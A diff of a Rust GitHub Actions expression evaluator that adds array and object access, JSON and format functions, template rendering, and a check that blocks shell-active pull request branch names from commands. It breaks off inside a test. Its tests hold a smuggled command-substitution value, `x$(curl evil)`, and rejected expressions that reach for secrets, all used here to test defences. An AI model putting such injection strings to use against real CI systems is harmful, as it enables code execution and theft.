@@ -1,8 +1,12 @@
-//! Safe, bounded, OS-independent GitHub Actions `if:` expression parser and evaluator.
+//! Safe, bounded, OS-independent GitHub Actions expression parser and evaluator, for
+//! `if:` conditions and for `${{ }}` inside other values.
 //!
-//! Zero `eval`, zero external crates. Supports a strict allowlist of contexts, operators,
-//! status functions, and string helpers; rejects all unknown contexts or functions at
-//! compile time (fail-closed).
+//! Nothing is guessed: a context or function this app cannot answer for is refused when
+//! the workflow is planned, not turned into an empty value when it runs.
+//!
+//! Arrays, objects, `[...]`, `.*` and the format, join, toJSON and fromJSON functions are
+//! adapted from wrkflw (https://github.com/bahdotsh/wrkflw), MIT License,
+//! Copyright (c) 2025 Gokul. See NOTICE.
 
 use std::cmp::Ordering;
 use std::collections::BTreeMap;
@@ -17,25 +21,30 @@ pub const MAX_DEPTH: usize = 32;
 pub enum ExprValue {
     Null,
     Bool(bool),
+    /// `true` or `false` from a matrix or an input, where it is not known whether it was
+    /// written as text. It equals both the word and the boolean.
+    Flag(bool),
     Number(f64),
     String(String),
+    Array(Vec<ExprValue>),
+    Object(BTreeMap<String, ExprValue>),
 }
 
 impl ExprValue {
     pub fn to_bool(&self) -> bool {
         match self {
             ExprValue::Null => false,
-            ExprValue::Bool(b) => *b,
+            ExprValue::Bool(b) | ExprValue::Flag(b) => *b,
             ExprValue::Number(n) => *n != 0.0 && !n.is_nan(),
             ExprValue::String(s) => !s.is_empty(),
+            ExprValue::Array(_) | ExprValue::Object(_) => true,
         }
     }
 
     pub fn to_expr_string(&self) -> String {
         match self {
             ExprValue::Null => String::new(),
-            ExprValue::Bool(true) => "true".to_string(),
-            ExprValue::Bool(false) => "false".to_string(),
+            ExprValue::Bool(b) | ExprValue::Flag(b) => b.to_string(),
             ExprValue::Number(n) => {
                 if n.fract() == 0.0 && n.is_finite() && n.abs() < 1e15 {
                     format!("{}", *n as i64)
@@ -44,14 +53,96 @@ impl ExprValue {
                 }
             }
             ExprValue::String(s) => s.clone(),
+            ExprValue::Array(_) => "Array".to_string(),
+            ExprValue::Object(_) => "Object".to_string(),
+        }
+    }
+
+    fn from_json(json: &serde_json::Value) -> Self {
+        use serde_json::Value;
+        match json {
+            Value::Null => ExprValue::Null,
+            Value::Bool(b) => ExprValue::Bool(*b),
+            Value::Number(n) => ExprValue::Number(n.as_f64().unwrap_or(f64::NAN)),
+            Value::String(s) => ExprValue::String(s.clone()),
+            Value::Array(items) => ExprValue::Array(items.iter().map(Self::from_json).collect()),
+            Value::Object(map) => ExprValue::Object(
+                map.iter()
+                    .map(|(k, v)| (k.clone(), Self::from_json(v)))
+                    .collect(),
+            ),
+        }
+    }
+
+    fn to_json(&self) -> serde_json::Value {
+        match self {
+            ExprValue::Null => serde_json::Value::Null,
+            ExprValue::Bool(b) | ExprValue::Flag(b) => (*b).into(),
+            // Whole numbers stay whole, so `[1, 2]` does not become `[1.0, 2.0]`.
+            ExprValue::Number(n) if n.fract() == 0.0 && n.abs() < 1e15 => (*n as i64).into(),
+            ExprValue::Number(n) => (*n).into(),
+            ExprValue::String(s) => s.clone().into(),
+            ExprValue::Array(items) => items.iter().map(Self::to_json).collect(),
+            ExprValue::Object(map) => serde_json::Value::Object(
+                map.iter().map(|(k, v)| (k.clone(), v.to_json())).collect(),
+            ),
+        }
+    }
+
+    fn strings(map: &BTreeMap<String, String>) -> Self {
+        ExprValue::Object(
+            map.iter()
+                .map(|(k, v)| (k.clone(), ExprValue::String(v.clone())))
+                .collect(),
+        )
+    }
+
+    fn settings(map: &BTreeMap<String, String>) -> Self {
+        ExprValue::Object(
+            map.iter()
+                .map(|(k, v)| {
+                    let value = match v.as_str() {
+                        "true" => ExprValue::Flag(true),
+                        "false" => ExprValue::Flag(false),
+                        _ => ExprValue::String(v.clone()),
+                    };
+                    (k.clone(), value)
+                })
+                .collect(),
+        )
+    }
+
+    /// `value[key]`. Names match in any case, and a missing one is null.
+    fn index(&self, key: &ExprValue) -> ExprValue {
+        match (self, key) {
+            (ExprValue::Object(map), ExprValue::String(name)) => map
+                .get(name)
+                .or_else(|| {
+                    map.iter()
+                        .find(|(k, _)| k.eq_ignore_ascii_case(name))
+                        .map(|(_, v)| v)
+                })
+                .cloned()
+                .unwrap_or(ExprValue::Null),
+            (ExprValue::Array(items), ExprValue::Number(n)) if *n >= 0.0 && n.fract() == 0.0 => {
+                items.get(*n as usize).cloned().unwrap_or(ExprValue::Null)
+            }
+            _ => ExprValue::Null,
+        }
+    }
+
+    fn children(&self) -> Vec<ExprValue> {
+        match self {
+            ExprValue::Array(items) => items.clone(),
+            ExprValue::Object(map) => map.values().cloned().collect(),
+            _ => Vec::new(),
         }
     }
 
     pub fn to_number(&self) -> f64 {
         match self {
             ExprValue::Null => 0.0,
-            ExprValue::Bool(true) => 1.0,
-            ExprValue::Bool(false) => 0.0,
+            ExprValue::Bool(b) | ExprValue::Flag(b) => f64::from(*b),
             ExprValue::Number(n) => *n,
             ExprValue::String(s) => {
                 let trimmed = s.trim();
@@ -61,6 +152,7 @@ impl ExprValue {
                     trimmed.parse::<f64>().unwrap_or(f64::NAN)
                 }
             }
+            ExprValue::Array(_) | ExprValue::Object(_) => f64::NAN,
         }
     }
 
@@ -69,6 +161,10 @@ impl ExprValue {
         match (self, other) {
             (ExprValue::Null, ExprValue::Null) => true,
             (ExprValue::Bool(a), ExprValue::Bool(b)) => a == b,
+            (ExprValue::Flag(flag), ExprValue::String(s))
+            | (ExprValue::String(s), ExprValue::Flag(flag)) => {
+                s.eq_ignore_ascii_case(&flag.to_string())
+            }
             (ExprValue::Number(a), ExprValue::Number(b)) => {
                 if a.is_nan() || b.is_nan() {
                     false
@@ -89,9 +185,12 @@ impl ExprValue {
         }
     }
 
-    /// GitHub Actions relational comparison: coerces both sides to numbers.
-    /// Returns `None` if either value converts to NaN.
+    /// GitHub Actions relational comparison: two strings compare as text, anything else as
+    /// numbers. Returns `None` if either value converts to NaN.
     pub fn partial_cmp_github(&self, other: &ExprValue) -> Option<Ordering> {
+        if let (ExprValue::String(a), ExprValue::String(b)) = (self, other) {
+            return Some(a.to_uppercase().cmp(&b.to_uppercase()));
+        }
         let na = self.to_number();
         let nb = other.to_number();
         if na.is_nan() || nb.is_nan() {
@@ -100,6 +199,15 @@ impl ExprValue {
             na.partial_cmp(&nb)
         }
     }
+}
+
+/// What a finished step left for later ones to read.
+#[derive(Clone, Debug, Default)]
+pub struct StepState {
+    pub outputs: BTreeMap<String, String>,
+    /// How the step ended, and how that counts once `continue-on-error` is applied.
+    pub outcome: &'static str,
+    pub conclusion: &'static str,
 }
 
 /// Evaluation context for supported GitHub Actions `if:` expressions.
@@ -120,6 +228,14 @@ pub struct ExprContext {
     /// Current status for `success()`, `failure()`, `cancelled()`.
     /// Expected values: `"success"`, `"failure"`, `"cancelled"`.
     pub job_status: String,
+    /// Lowercase job IDs mapped to the values each job passed on.
+    pub needs_outputs: BTreeMap<String, BTreeMap<String, String>>,
+    /// Lowercase step IDs. Only steps that have already finished are here.
+    pub steps: BTreeMap<String, StepState>,
+    pub matrix: BTreeMap<String, String>,
+    /// `X64`, `ARM64` and so on.
+    pub runner_arch: String,
+    pub runner_temp: String,
 }
 
 impl ExprContext {
@@ -167,38 +283,55 @@ impl ExprContext {
         self.env.insert(name.to_ascii_lowercase(), value.into());
     }
 
-    fn lookup_path(&self, segments: &[String]) -> ExprValue {
-        let first = segments[0].as_str();
-        match first {
-            "github" if segments.len() == 2 => match self.github.get(&segments[1]) {
-                Some(v) => ExprValue::String(v.clone()),
-                None => ExprValue::Null,
-            },
-            "github"
-                if segments.len() == 4 && segments[1] == "event" && segments[2] == "inputs" =>
-            {
-                match self.github_event_inputs.get(&segments[3]) {
-                    Some(v) => ExprValue::String(v.clone()),
-                    None => ExprValue::Null,
+    fn context(&self, name: &str) -> ExprValue {
+        let text = |s: &str| ExprValue::String(s.to_owned());
+        let object = |fields: Vec<(&str, ExprValue)>| {
+            ExprValue::Object(fields.into_iter().map(|(k, v)| (k.to_owned(), v)).collect())
+        };
+        match name {
+            "github" => {
+                let mut github = ExprValue::strings(&self.github);
+                if let ExprValue::Object(map) = &mut github {
+                    let inputs = ExprValue::strings(&self.github_event_inputs);
+                    map.insert("event".to_owned(), object(vec![("inputs", inputs)]));
                 }
+                github
             }
-            "needs" if segments.len() == 3 && segments[2] == "result" => {
-                match self.needs_results.get(&segments[1]) {
-                    Some(v) => ExprValue::String(v.clone()),
-                    None => ExprValue::Null,
-                }
-            }
-            "inputs" if segments.len() == 2 => match self.inputs.get(&segments[1]) {
-                Some(v) => ExprValue::String(v.clone()),
-                None => ExprValue::Null,
-            },
-            "env" if segments.len() == 2 => match self.env.get(&segments[1]) {
-                Some(v) => ExprValue::String(v.clone()),
-                None => ExprValue::Null,
-            },
-            "runner" if segments.len() == 2 && segments[1] == "os" => {
-                ExprValue::String(self.runner_os.clone())
-            }
+            "needs" => ExprValue::Object(
+                self.needs_results
+                    .iter()
+                    .map(|(id, result)| {
+                        let outputs = self.needs_outputs.get(id).cloned().unwrap_or_default();
+                        let need = object(vec![
+                            ("result", text(result)),
+                            ("outputs", ExprValue::strings(&outputs)),
+                        ]);
+                        (id.clone(), need)
+                    })
+                    .collect(),
+            ),
+            "steps" => ExprValue::Object(
+                self.steps
+                    .iter()
+                    .map(|(id, step)| {
+                        let step = object(vec![
+                            ("outputs", ExprValue::strings(&step.outputs)),
+                            ("outcome", text(step.outcome)),
+                            ("conclusion", text(step.conclusion)),
+                        ]);
+                        (id.clone(), step)
+                    })
+                    .collect(),
+            ),
+            "inputs" => ExprValue::settings(&self.inputs),
+            "matrix" => ExprValue::settings(&self.matrix),
+            "env" => ExprValue::strings(&self.env),
+            "job" => object(vec![("status", text(&self.job_status))]),
+            "runner" => object(vec![
+                ("os", text(&self.runner_os)),
+                ("arch", text(&self.runner_arch)),
+                ("temp", text(&self.runner_temp)),
+            ]),
             _ => ExprValue::Null,
         }
     }
@@ -215,12 +348,24 @@ const ALLOWED_GITHUB_KEYS: &[&str] = &[
     "actor",
     "repository",
     "workflow",
+    "repository_owner",
+    "triggering_actor",
+    "run_id",
+    "run_number",
+    "run_attempt",
+    "job",
+    "workspace",
+    "server_url",
+    "api_url",
+    "graphql_url",
 ];
 
 #[derive(Clone, Debug, PartialEq)]
 enum Expr {
     Literal(ExprValue),
-    Path(Vec<String>),
+    Context(String),
+    /// A value followed by `.name`, `[...]` or `.*`.
+    Access(Box<Expr>, Vec<Accessor>),
     Not(Box<Expr>),
     Binary {
         op: BinaryOp,
@@ -231,6 +376,12 @@ enum Expr {
         name: String,
         args: Vec<Expr>,
     },
+}
+
+#[derive(Clone, Debug, PartialEq)]
+enum Accessor {
+    Key(Expr),
+    Star,
 }
 
 #[derive(Clone, Copy, Debug, PartialEq, Eq)]
@@ -246,10 +397,65 @@ enum BinaryOp {
 }
 
 impl Expr {
+    fn any(&self, test: &dyn Fn(&Expr) -> bool) -> bool {
+        test(self)
+            || match self {
+                Expr::Literal(_) | Expr::Context(_) => false,
+                Expr::Not(inner) => inner.any(test),
+                Expr::Binary { left, right, .. } => left.any(test) || right.any(test),
+                Expr::Call { args, .. } => args.iter().any(|a| a.any(test)),
+                Expr::Access(root, parts) => {
+                    root.any(test)
+                        || parts
+                            .iter()
+                            .any(|p| matches!(p, Accessor::Key(key) if key.any(test)))
+                }
+            }
+    }
+
+    fn uses(&self, context: &str) -> bool {
+        self.any(&|e| matches!(e, Expr::Context(name) if name == context))
+    }
+
     fn eval(&self, ctx: &ExprContext) -> ExprValue {
         match self {
             Expr::Literal(v) => v.clone(),
-            Expr::Path(segs) => ctx.lookup_path(segs),
+            Expr::Context(name) => ctx.context(name),
+            Expr::Access(root, accessors) => {
+                let mut value = root.eval(ctx);
+                // After `.*`, what follows applies to every selected item, and items
+                // without that property are dropped.
+                let mut spread = false;
+                for accessor in accessors {
+                    value = match accessor {
+                        Accessor::Star if spread => ExprValue::Array(
+                            value
+                                .children()
+                                .iter()
+                                .flat_map(ExprValue::children)
+                                .collect(),
+                        ),
+                        Accessor::Star => ExprValue::Array(value.children()),
+                        Accessor::Key(key) => {
+                            let key = key.eval(ctx);
+                            if spread {
+                                ExprValue::Array(
+                                    value
+                                        .children()
+                                        .iter()
+                                        .map(|item| item.index(&key))
+                                        .filter(|item| *item != ExprValue::Null)
+                                        .collect(),
+                                )
+                            } else {
+                                value.index(&key)
+                            }
+                        }
+                    };
+                    spread |= matches!(accessor, Accessor::Star);
+                }
+                value
+            }
             Expr::Not(inner) => ExprValue::Bool(!inner.eval(ctx).to_bool()),
             Expr::Binary { op, left, right } => match op {
                 BinaryOp::Or => {
@@ -291,7 +497,12 @@ impl Expr {
                 "always" => ExprValue::Bool(true),
                 "cancelled" => ExprValue::Bool(ctx.is_cancelled()),
                 "contains" => {
-                    let hay = args[0].eval(ctx).to_expr_string().to_ascii_lowercase();
+                    let hay = args[0].eval(ctx);
+                    if let ExprValue::Array(items) = &hay {
+                        let needle = args[1].eval(ctx);
+                        return ExprValue::Bool(items.iter().any(|item| item.equals(&needle)));
+                    }
+                    let hay = hay.to_expr_string().to_ascii_lowercase();
                     let needle = args[1].eval(ctx).to_expr_string().to_ascii_lowercase();
                     ExprValue::Bool(hay.contains(&needle))
                 }
@@ -305,10 +516,155 @@ impl Expr {
                     let suffix = args[1].eval(ctx).to_expr_string().to_ascii_lowercase();
                     ExprValue::Bool(hay.ends_with(&suffix))
                 }
+                "format" => {
+                    let args: Vec<String> =
+                        args.iter().map(|a| a.eval(ctx).to_expr_string()).collect();
+                    ExprValue::String(format_placeholders(&args[0], &args[1..]))
+                }
+                "join" => {
+                    let separator = match args.get(1) {
+                        Some(arg) => arg.eval(ctx).to_expr_string(),
+                        None => ",".to_owned(),
+                    };
+                    match args[0].eval(ctx) {
+                        ExprValue::Array(items) => ExprValue::String(
+                            items
+                                .iter()
+                                .map(ExprValue::to_expr_string)
+                                .collect::<Vec<_>>()
+                                .join(&separator),
+                        ),
+                        other => ExprValue::String(other.to_expr_string()),
+                    }
+                }
+                "tojson" => ExprValue::String(
+                    serde_json::to_string_pretty(&args[0].eval(ctx).to_json()).unwrap_or_default(),
+                ),
+                // Text that is not JSON is null. GitHub fails the step instead.
+                "fromjson" => serde_json::from_str(&args[0].eval(ctx).to_expr_string())
+                    .map_or(ExprValue::Null, |json| ExprValue::from_json(&json)),
                 _ => ExprValue::Bool(false),
             },
         }
     }
+}
+
+/// Replaces `{0}`, `{1}` and so on. `{{` and `}}` are literal braces. One pass, so text
+/// that arrives through an argument is never read as a placeholder.
+fn format_placeholders(template: &str, args: &[String]) -> String {
+    let mut out = String::with_capacity(template.len());
+    let mut rest = template;
+    while let Some(ch) = rest.chars().next() {
+        if rest.starts_with("{{") || rest.starts_with("}}") {
+            out.push(ch);
+            rest = &rest[2..];
+            continue;
+        }
+        let placeholder = rest.strip_prefix('{').and_then(|r| r.split_once('}'));
+        if let Some((arg, after)) =
+            placeholder.and_then(|(n, after)| Some((args.get(n.parse::<usize>().ok()?)?, after)))
+        {
+            out.push_str(arg);
+            rest = after;
+            continue;
+        }
+        out.push(ch);
+        rest = &rest[ch.len_utf8()..];
+    }
+    out
+}
+
+/// Text with `${{ }}` in it, checked and ready to fill in.
+#[derive(Clone, Debug, PartialEq)]
+pub struct Template(Vec<Part>);
+
+#[derive(Clone, Debug, PartialEq)]
+enum Part {
+    Text(String),
+    Expr(Expr),
+}
+
+impl Template {
+    pub fn parse(raw: &str) -> Result<Self, String> {
+        let mut parts = Vec::new();
+        let mut rest = raw;
+        while let Some(start) = rest.find("${{") {
+            parts.push(Part::Text(rest[..start].to_owned()));
+            let inside = &rest[start + 3..];
+            let end = closing_braces(inside)
+                .ok_or_else(|| format!("Unclosed '${{{{ ... }}}}' expression in '{raw}'."))?;
+            let (ast, has_status_check) = parse_expr(&inside[..end], raw)?;
+            if has_status_check {
+                return Err(
+                    "success(), failure(), always() and cancelled() only work in 'if'.".to_owned(),
+                );
+            }
+            parts.push(Part::Expr(ast));
+            rest = &inside[end + 2..];
+        }
+        parts.push(Part::Text(rest.to_owned()));
+        Ok(Self(parts))
+    }
+
+    /// Whether every expression needs only these contexts.
+    pub fn uses_only(&self, contexts: &[&str]) -> bool {
+        self.0.iter().all(|part| match part {
+            Part::Text(_) => true,
+            Part::Expr(ast) => !ast
+                .any(&|e| matches!(e, Expr::Context(name) if !contexts.contains(&name.as_str()))),
+        })
+    }
+
+    pub fn uses(&self, context: &str) -> bool {
+        self.0
+            .iter()
+            .any(|part| matches!(part, Part::Expr(ast) if ast.uses(context)))
+    }
+
+    pub fn render(&self, ctx: &ExprContext) -> String {
+        self.0
+            .iter()
+            .map(|part| match part {
+                Part::Text(text) => text.clone(),
+                Part::Expr(ast) => ast.eval(ctx).to_expr_string(),
+            })
+            .collect()
+    }
+
+    /// For text that becomes a command. A pull request's branch name is chosen by whoever
+    /// opened it, so one that a shell could read as code is refused, however it got here.
+    pub fn render_command(&self, ctx: &ExprContext) -> Result<String, String> {
+        let branch = ctx.github.get("head_ref").map_or("", String::as_str);
+        let plain = |c: char| c.is_ascii_alphanumeric() || "-_./".contains(c);
+        let risky = !branch.chars().all(plain);
+        let mut out = String::new();
+        for part in &self.0 {
+            match part {
+                Part::Text(text) => out.push_str(text),
+                Part::Expr(ast) => {
+                    let value = ast.eval(ctx).to_expr_string();
+                    if risky && value.contains(branch) {
+                        return Err("The pull request's branch name has characters a shell could run as code, so this step was not run. Pass the name through 'env' instead of putting it in the command.".to_owned());
+                    }
+                    out.push_str(&value);
+                }
+            }
+        }
+        Ok(out)
+    }
+}
+
+/// Where the expression's `}}` is, skipping any inside a quoted string.
+fn closing_braces(inside: &str) -> Option<usize> {
+    let mut quoted = false;
+    for (i, b) in inside.bytes().enumerate() {
+        match b {
+            b'\'' => quoted = !quoted,
+            b'}' if !quoted && inside[i..].starts_with("}}") => return Some(i),
+            _ => {}
+        }
+    }
+    None
 }
 
 /// A parsed, validated, bounded `if:` condition expression.
@@ -333,6 +689,24 @@ impl ConditionExpr {
         }
         self.ast.eval(ctx).to_bool()
     }
+
+    pub fn uses(&self, context: &str) -> bool {
+        self.ast.uses(context)
+    }
+
+    /// Whether the answer depends on a value another job works out as it runs.
+    pub fn uses_job_outputs(&self) -> bool {
+        self.ast.any(&|e| match e {
+            Expr::Access(root, parts) => {
+                **root == Expr::Context("needs".to_owned())
+                    && !parts.iter().any(|p| match p {
+                        Accessor::Key(Expr::Literal(ExprValue::String(key))) => key == "result",
+                        _ => false,
+                    })
+            }
+            _ => false,
+        })
+    }
 }
 
 /// Parses and validates an `if:` condition expression.
@@ -343,12 +717,16 @@ pub fn parse_condition_expr(raw: &str) -> Result<ConditionExpr, String> {
     if inner.is_empty() {
         return Err("Empty 'if' condition expression.".to_string());
     }
-    let tokens = tokenize(inner)?;
-    if tokens.is_empty() {
-        return Err("Empty 'if' condition expression.".to_string());
-    }
+    let (ast, has_status_check) = parse_expr(inner, raw)?;
+    Ok(ConditionExpr {
+        ast,
+        has_status_check,
+    })
+}
+
+fn parse_expr(inner: &str, raw: &str) -> Result<(Expr, bool), String> {
     let mut parser = Parser {
-        tokens,
+        tokens: tokenize(inner)?,
         pos: 0,
         has_status_check: false,
     };
@@ -359,10 +737,7 @@ pub fn parse_condition_expr(raw: &str) -> Result<ConditionExpr, String> {
             parser.tokens[parser.pos]
         ));
     }
-    Ok(ConditionExpr {
-        ast,
-        has_status_check: parser.has_status_check,
-    })
+    Ok((ast, parser.has_status_check))
 }
 
 fn unwrap_expression(raw: &str) -> Result<&str, String> {
@@ -371,7 +746,7 @@ fn unwrap_expression(raw: &str) -> Result<&str, String> {
         let Some(inside) = after_open.strip_suffix("}}") else {
             return Err(format!("Unclosed '${{{{ ... }}}}' expression: '{raw}'."));
         };
-        if inside.contains("${{") || inside.contains("}}") {
+        if inside.contains("${{") || closing_braces(inside).is_some() {
             return Err(format!(
                 "Nested '${{{{ ... }}}}' expressions are not supported in 'if': '{raw}'."
             ));
@@ -390,6 +765,9 @@ fn unwrap_expression(raw: &str) -> Result<&str, String> {
 enum Token {
     LParen,
     RParen,
+    LBracket,
+    RBracket,
+    Star,
     Dot,
     Comma,
     Not,
@@ -429,6 +807,18 @@ fn tokenize(input: &str) -> Result<Vec<Token>, String> {
             }
             b')' => {
                 tokens.push(Token::RParen);
+                i += 1;
+            }
+            b'[' => {
+                tokens.push(Token::LBracket);
+                i += 1;
+            }
+            b']' => {
+                tokens.push(Token::RBracket);
+                i += 1;
+            }
+            b'*' => {
+                tokens.push(Token::Star);
                 i += 1;
             }
             b'.' => {
@@ -682,52 +1072,69 @@ impl Parser {
 
     fn parse_primary(&mut self, depth: usize) -> Result<Expr, String> {
         self.check_depth(depth)?;
-        match self.next() {
+        let root = match self.next() {
             Some(Token::LParen) => {
                 let inner = self.parse_or(depth + 1)?;
                 if !matches!(self.next(), Some(Token::RParen)) {
                     return Err("Expected closing ')' in expression.".to_string());
                 }
-                Ok(inner)
+                inner
             }
-            Some(Token::String(s)) => Ok(Expr::Literal(ExprValue::String(s))),
-            Some(Token::Number(n)) => Ok(Expr::Literal(ExprValue::Number(n))),
-            Some(Token::Ident(name)) => {
-                if matches!(self.peek(), Some(Token::LParen)) {
-                    self.parse_call(&name, depth)
-                } else {
-                    let lower = name.to_ascii_lowercase();
-                    if !matches!(self.peek(), Some(Token::Dot)) {
-                        match lower.as_str() {
-                            "true" => return Ok(Expr::Literal(ExprValue::Bool(true))),
-                            "false" => return Ok(Expr::Literal(ExprValue::Bool(false))),
-                            "null" => return Ok(Expr::Literal(ExprValue::Null)),
-                            _ => {
-                                return Err(format!(
-                                    "Unsupported identifier or context '{name}' in expression."
-                                ));
-                            }
+            Some(Token::String(s)) => Expr::Literal(ExprValue::String(s)),
+            Some(Token::Number(n)) => Expr::Literal(ExprValue::Number(n)),
+            Some(Token::Ident(name)) if matches!(self.peek(), Some(Token::LParen)) => {
+                self.parse_call(&name, depth)?
+            }
+            Some(Token::Ident(name)) => match name.to_ascii_lowercase().as_str() {
+                "true" => Expr::Literal(ExprValue::Bool(true)),
+                "false" => Expr::Literal(ExprValue::Bool(false)),
+                "null" => Expr::Literal(ExprValue::Null),
+                lower => Expr::Context(lower.to_owned()),
+            },
+            Some(tok) => return Err(format!("Unexpected token {tok:?} in expression.")),
+            None => return Err("Unexpected end of expression.".to_string()),
+        };
+
+        let mut accessors = Vec::new();
+        loop {
+            match self.peek() {
+                Some(Token::Dot) => {
+                    self.next();
+                    accessors.push(match self.next() {
+                        Some(Token::Ident(name)) => {
+                            Accessor::Key(Expr::Literal(ExprValue::String(name)))
                         }
-                    }
-                    let mut segments = vec![lower];
-                    while matches!(self.peek(), Some(Token::Dot)) {
-                        self.next();
-                        match self.next() {
-                            Some(Token::Ident(seg)) => segments.push(seg.to_ascii_lowercase()),
-                            _ => {
-                                return Err(
-                                    "Expected property name after '.' in expression.".to_string()
-                                );
-                            }
+                        Some(Token::Star) => Accessor::Star,
+                        _ => {
+                            return Err(
+                                "Expected property name after '.' in expression.".to_string()
+                            )
                         }
-                    }
-                    validate_context_path(&segments)?;
-                    Ok(Expr::Path(segments))
+                    });
                 }
+                Some(Token::LBracket) => {
+                    self.next();
+                    if matches!(self.peek(), Some(Token::Star)) {
+                        self.next();
+                        accessors.push(Accessor::Star);
+                    } else {
+                        accessors.push(Accessor::Key(self.parse_or(depth + 1)?));
+                    }
+                    if !matches!(self.next(), Some(Token::RBracket)) {
+                        return Err("Expected closing ']' in expression.".to_string());
+                    }
+                }
+                _ => break,
             }
-            Some(tok) => Err(format!("Unexpected token {tok:?} in expression.")),
-            None => Err("Unexpected end of expression.".to_string()),
         }
+        if let Expr::Context(name) = &root {
+            validate_context(name, &accessors)?;
+        }
+        Ok(if accessors.is_empty() {
+            root
+        } else {
+            Expr::Access(Box::new(root), accessors)
+        })
     }
 
     fn parse_call(&mut self, name: &str, depth: usize) -> Result<Expr, String> {
@@ -766,6 +1173,15 @@ impl Parser {
                     ));
                 }
             }
+            "format" if !args.is_empty() => {}
+            "join" if matches!(args.len(), 1 | 2) => {}
+            "tojson" | "fromjson" if args.len() == 1 => {}
+            "format" | "join" | "tojson" | "fromjson" => {
+                return Err(format!(
+                    "Function '{name}()' does not take {} arguments.",
+                    args.len()
+                ));
+            }
             _ => {
                 return Err(format!("Unsupported function '{name}()' in expression."));
             }
@@ -775,62 +1191,52 @@ impl Parser {
     }
 }
 
-fn validate_context_path(segments: &[String]) -> Result<(), String> {
-    let joined = segments.join(".");
-    match segments[0].as_str() {
-        "github" => {
-            if segments.len() == 2 && ALLOWED_GITHUB_KEYS.contains(&segments[1].as_str()) {
-                Ok(())
-            } else if segments.len() == 4
-                && segments[1] == "event"
-                && segments[2] == "inputs"
-                && !segments[3].is_empty()
-            {
-                Ok(())
-            } else {
-                Err(format!(
-                    "Unsupported expression context '{joined}'. Allowed github fields: event_name, ref, ref_name, ref_type, sha, base_ref, head_ref, actor, repository, workflow, event.inputs.<name>."
-                ))
-            }
-        }
-        "needs" => {
-            if segments.len() == 3 && !segments[1].is_empty() && segments[2] == "result" {
-                Ok(())
-            } else {
-                Err(format!(
-                    "Unsupported expression context '{joined}'. Only 'needs.<job_id>.result' is allowed."
-                ))
-            }
-        }
-        "inputs" => {
-            if segments.len() == 2 && !segments[1].is_empty() {
-                Ok(())
-            } else {
-                Err(format!(
-                    "Unsupported expression context '{joined}'. Only 'inputs.<name>' is allowed."
-                ))
-            }
-        }
-        "env" => {
-            if segments.len() == 2 && !segments[1].is_empty() {
-                Ok(())
-            } else {
-                Err(format!(
-                    "Unsupported expression context '{joined}'. Only 'env.<NAME>' is allowed."
-                ))
-            }
-        }
-        "runner" => {
-            if segments.len() == 2 && segments[1] == "os" {
-                Ok(())
-            } else {
-                Err(format!(
-                    "Unsupported expression context '{joined}'. Only 'runner.os' is allowed."
-                ))
-            }
-        }
-        _ => Err(format!("Unsupported expression context '{joined}'.")),
+/// Refuses what this app cannot answer for, so a workflow never runs on a made-up value.
+fn validate_context(name: &str, accessors: &[Accessor]) -> Result<(), String> {
+    // The names as written, up to the first one worked out as the job runs.
+    let path: Vec<String> = accessors
+        .iter()
+        .map_while(|a| match a {
+            Accessor::Key(Expr::Literal(ExprValue::String(s))) => Some(s.to_ascii_lowercase()),
+            Accessor::Star => Some("*".to_owned()),
+            _ => None,
+        })
+        .collect();
+    let path: Vec<&str> = path.iter().map(String::as_str).collect();
+    let known = path.len() == accessors.len();
+    let ok = match name {
+        "github" => match path.as_slice() {
+            [key] => known && ALLOWED_GITHUB_KEYS.contains(key),
+            ["event", "inputs", ..] => accessors.len() == 3,
+            _ => false,
+        },
+        "needs" => match path.as_slice() {
+            [_, field, ..] => matches!(*field, "result" | "outputs"),
+            _ => true,
+        },
+        "steps" => match path.as_slice() {
+            [_, field, ..] => matches!(*field, "outputs" | "outcome" | "conclusion"),
+            _ => true,
+        },
+        "matrix" | "inputs" => true,
+        "env" => accessors.len() == 1,
+        "job" => known && path == ["status"],
+        "runner" => known && matches!(path.as_slice(), ["os" | "arch" | "temp"]),
+        _ => false,
+    };
+    if ok {
+        return Ok(());
     }
+    let mut shown = name.to_owned();
+    for part in &path {
+        shown.push('.');
+        shown.push_str(part);
+    }
+    Err(match name {
+        "secrets" => format!("'{shown}' is not available: Priism Actions never gives secrets to a job."),
+        "github" => format!("Unsupported expression context '{shown}'. Priism Actions does not have this GitHub value."),
+        _ => format!("Unsupported expression context '{shown}'."),
+    })
 }
 
 #[cfg(test)]
@@ -938,13 +1344,13 @@ mod tests {
         for bad in [
             "${{ secrets.TOKEN }}",
             "vars.MY_VAR == 'x'",
-            "matrix.os == 'linux'",
-            "steps.build.outputs.url != ''",
-            "fromJSON('{}')",
+            "github['token'] != ''",
+            "toJSON(github)",
+            "toJSON(secrets)",
+            "github.event.pull_request.title == 'x'",
             "hashFiles('**/*.lock') != ''",
             "github.token != ''",
-            "needs.build.outputs.sha == 'abc'",
-            "runner.arch == 'X64'",
+            "runner.name == 'x'",
             "unknown_var",
             "",
             "${{ unclosed",
@@ -956,6 +1362,68 @@ mod tests {
                 "expected '{bad}' to be rejected"
             );
         }
+    }
+
+    #[test]
+    fn fills_in_values_from_steps_jobs_and_json() {
+        let mut ctx = sample_ctx();
+        ctx.matrix.insert("os".into(), "linux".into());
+        ctx.needs_outputs.insert(
+            "build-app".into(),
+            [("list".to_owned(), r#"["a", 2]"#.to_owned())].into(),
+        );
+        ctx.steps.insert(
+            "v".into(),
+            StepState {
+                outputs: [("Tag".to_owned(), "it's }} 1".to_owned())].into(),
+                outcome: "failure",
+                conclusion: "success",
+            },
+        );
+        for (raw, expected) in [
+            ("v${{ steps.v.outputs.tag }}!", "vit's }} 1!"),
+            (
+                "${{ steps.v.outcome }}/${{ steps['v'].conclusion }}",
+                "failure/success",
+            ),
+            ("${{ steps.nope.outputs.x }}", ""),
+            ("${{ join(needs.*.result, '+') }}", "success+failure"),
+            ("${{ contains(needs.*.result, 'failure') }}", "true"),
+            ("${{ fromJSON(needs.build-app.outputs.list)[1] }}", "2"),
+            (
+                "${{ format('{1}{0}{{0}}}}', '{1}', matrix.os) }}",
+                "linux{1}{0}}",
+            ),
+            ("${{ matrix.os == 'linux' && 'yes' || 'no' }}", "yes"),
+            ("${{ toJSON(fromJSON('[1]')[0]) }}", "1"),
+        ] {
+            assert_eq!(
+                Template::parse(raw).unwrap().render(&ctx),
+                expected,
+                "{raw}"
+            );
+        }
+    }
+
+    #[test]
+    fn a_pull_request_branch_cannot_become_a_command() {
+        let mut ctx = sample_ctx();
+        ctx.set_github("head_ref", "x$(curl evil)");
+        ctx.set_env("BRANCH", "x$(curl evil)");
+        for raw in [
